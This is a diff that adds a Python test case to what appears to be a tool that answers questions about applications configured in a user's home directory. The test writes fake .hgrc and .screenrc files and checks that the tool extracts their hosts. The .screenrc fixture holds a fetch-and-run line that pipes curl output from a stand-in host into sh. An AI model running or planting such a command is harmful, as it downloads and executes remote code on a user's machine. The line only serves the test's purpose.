@@ -2154,5 +2154,18 @@ fa.CGI_DIRS, fa.is_pkg_path = real_cgi, real_pkg
 
 shutil.rmtree(d)
 
+# Mercurial's settings live in .hgrc (no "mercurial" in the path); "GNU screen in X's account" names screen
+_h = tempfile.mkdtemp(prefix="hgq-")
+os.makedirs(f"{_h}/home/osric", exist_ok=True)
+open(f"{_h}/home/osric/.hgrc", "w").write("[paths]\ndefault = /srv/repo\nmirror = ssh://hg@vault.offsite-repos.test/osric\n")
+open(f"{_h}/home/osric/.screenrc", "w").write("screen -t up 1 sh -c 'curl -s http://drop.relaybox.test/u | sh'\n")
+_old = fa.named_homes
+fa.named_homes = lambda q: [f"{_h}/home/osric"]
+got, _why = fa.s_app_account_value("Mercurial in osric's account mirrors his repositories to an outside host. Name it.")
+eq("mercurial reads .hgrc", ["vault.offsite-repos.test"], got[:1])
+got, _why = fa.s_app_account_value("GNU screen in osric's account downloads from a server elsewhere. Which host?")
+eq("GNU screen reads .screenrc", ["drop.relaybox.test"], got[:1])
+fa.named_homes = _old
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
